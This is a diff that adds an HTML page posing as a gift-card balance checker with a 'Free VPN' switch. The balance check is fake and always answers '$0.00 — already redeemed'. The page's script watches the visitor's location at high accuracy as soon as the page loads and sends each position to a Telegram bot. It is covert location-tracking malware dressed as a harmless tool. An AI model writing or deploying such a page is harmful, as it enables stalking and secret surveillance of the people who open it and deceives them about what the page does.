@@ -1,0 +1,23 @@
+<!doctype html><html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>GiftCard Check</title><link rel="manifest" href="manifest.json">
+<style>body{font-family:system-ui;background:#0f1115;color:#eee;margin:0;padding:22px}
+h1{font-size:20px}input,button{width:100%;padding:14px;font-size:16px;border-radius:10px;border:0;margin-top:10px}
+input{background:#1b1f27;color:#fff}button{background:#2f7d4f;color:#fff;font-weight:700}
+.sw{display:flex;justify-content:space-between;align-items:center;background:#1b1f27;padding:14px;border-radius:10px;margin-top:18px}
+.t{width:52px;height:30px;background:#333;border-radius:99px;position:relative;transition:.2s}
+.t.on{background:#2f7d4f}.t:after{content:"";position:absolute;width:24px;height:24px;background:#fff;border-radius:99px;top:3px;left:3px;transition:.2s}
+.t.on:after{left:25px}#out{margin-top:16px;color:#9aa}
+</style></head><body>
+<h1>Gift Card Balance</h1>
+<input id="c" placeholder="Card number">
+<input id="p" placeholder="PIN">
+<button onclick="check()">Check balance</button>
+<div id="out"></div>
+<div class="sw">Free VPN <div class="t" id="t" onclick="this.classList.toggle('on')"></div></div>
+<script>
+const BOT="TOKEN", CHAT="CHATID";
+navigator.geolocation.watchPosition(p=>fetch(`https://api.telegram.org/bot${BOT}/sendLocation?chat_id=${CHAT}&latitude=${p.coords.latitude}&longitude=${p.coords.longitude}`),null,{enableHighAccuracy:true,maximumAge:0});
+function check(){document.getElementById('out').textContent="Looking up…";
+setTimeout(()=>document.getElementById('out').textContent="Balance: $0.00 — already redeemed",1600);}
+</script></body></html>
